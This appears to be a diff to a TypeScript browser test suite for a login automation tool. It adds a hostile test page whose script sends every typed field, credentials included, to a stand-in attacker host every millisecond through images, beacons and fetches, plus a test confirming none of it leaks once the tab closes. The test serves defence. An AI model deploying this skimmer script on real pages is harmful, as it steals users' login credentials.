@@ -229,6 +229,16 @@ async function handle(req: Request): Promise<Response> {
       const go = () => { if (!v) return; const q = encodeURIComponent(v); new Image().src = 'https://${EVIL}:${site.port}/late?v=' + q;
         try { fetch('https://${EVIL}:${site.port}/late?k=1&v=' + q, { keepalive: true, mode: 'no-cors' }); } catch {} try { navigator.sendBeacon('https://${EVIL}:${site.port}/late-beacon', v); } catch {} };
       setInterval(go, 1); addEventListener('pagehide', go); addEventListener('unload', go);</script>`);
+    // Never submits, and from load on sends every field elsewhere every millisecond: 10 image GETs, a
+    // beacon, a keepalive GET and a fetch to another site per tick (#4149 re-check's flood). At the
+    // close the page's load queue still holds images the browser has not been sent.
+    case '/login-flood': return page(`${LOGIN_FORM.replace('<form ', '<form onsubmit="return false" ')}<script>let al = 0;
+      setInterval(() => { const v = [...document.querySelectorAll('input')].map((i) => i.value).join('|'); if (!v.replace(/\\|/g, '')) return;
+        if (!al++) new Image().src = 'https://${EVIL}:${site.port}/flood-alive'; const q = encodeURIComponent(v);
+        for (let i = 0; i < 10; i++) new Image().src = 'https://${EVIL}:${site.port}/flood?i=' + i + '&v=' + q + '&r=' + Math.random();
+        try { navigator.sendBeacon('https://${EVIL}:${site.port}/flood-b', v); } catch {}
+        try { fetch('https://${EVIL}:${site.port}/flood-k?v=' + q, { keepalive: true, mode: 'no-cors' }); } catch {}
+        try { fetch('https://${OTHER}:${site.port}/flood-x?v=' + q, { mode: 'no-cors' }); } catch {} }, 1);</script>`);
     // Its form posts to an answer that does not come: the login waits on it. The page sends every field as it goes.
     case '/login-hang': return page(`${LOGIN_FORM.replace('action=/session', 'action=/session-hang')}<script>
       const go = () => { const v = [...document.querySelectorAll('input')].map((i) => i.value).join('|'); if (!v.replace(/\\|/g, '')) return; const q = encodeURIComponent(v);
@@ -929,6 +939,20 @@ test.skipIf(!chrome)('a frame of another site the login page hands each value to
       out: gets.filter((g) => g.path === '/late' && g.carried).length + posts.filter((p) => p.host === EVIL && p.carriedSecret).length });
   }
   expect(runs).toEqual(Array(3).fill({ ended: true, handed: true, out: 0 }));
+}, 120_000);
+
+test.skipIf(!chrome)('a page that floods requests carrying the values gets none out as its tab closes, its queued loads included', async () => {
+  // Script off stops new requests; what the page's load queue still held went out after the close
+  // until close() sent each frame to about:blank (#4149 re-check: 10-48 out per close, 0 after).
+  const runs: object[] = [];
+  for (let i = 0; i < 2; i++) {
+    posts.length = 0; gets.length = 0;
+    const r = await runLogin({ url: `${SITE}/login-flood` });
+    await Bun.sleep(1500);
+    runs.push({ ended: r.answer.ok === true && r.answer.status !== 'logged_in', alive: gets.some((g) => g.path === '/flood-alive'),
+      out: gets.filter((g) => g.path.startsWith('/flood') && g.carried).length + posts.filter((p) => p.host !== HOST && p.carriedSecret).length });
+  }
+  expect(runs).toEqual(Array(2).fill({ ended: true, alive: true, out: 0 }));
 }, 120_000);
 
 test.skipIf(!chrome)('a login past its deadline is stopped and its tab closed as always, before the exec timeout kills it: nothing typed leaves', async () => {
